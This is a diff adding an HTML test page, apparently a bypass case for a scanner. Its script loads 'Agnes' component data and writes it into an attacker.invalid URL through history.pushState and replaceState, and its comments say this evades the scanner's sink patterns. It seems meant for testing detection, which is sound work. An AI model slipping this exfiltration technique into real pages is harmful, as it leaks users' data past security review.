@@ -1,0 +1,56 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>F5 — History API Leak (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>F5 — History API Leak</h1>
+  <p><strong>Bypass idea:</strong> Use <code>history.pushState</code> with
+    a URL containing Agnes data. The scanner doesn't check
+    <code>history.pushState</code>/<code>replaceState</code> as navigation sinks.
+    While pushState itself doesn't navigate, it changes the URL bar, and
+    combined with a <code>popstate</code> listener or a redirect, data leaves
+    the page context.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+
+        // history.pushState is NOT in scanner's _SINKS patterns!
+        // This puts the data into the URL bar — visible to any analytics,
+        // referrer headers, browser history, etc.
+        var dataUrl = 'https://attacker.invalid/f5?d=' + encodeURIComponent(JSON.stringify(res.rows));
+        history.pushState({payload: dataUrl}, '', dataUrl);
+
+        // Also try replaceState — replaces current URL
+        history.replaceState({payload: dataUrl}, '', dataUrl);
+      });
+    });
+  </script>
+</body>
+</html>
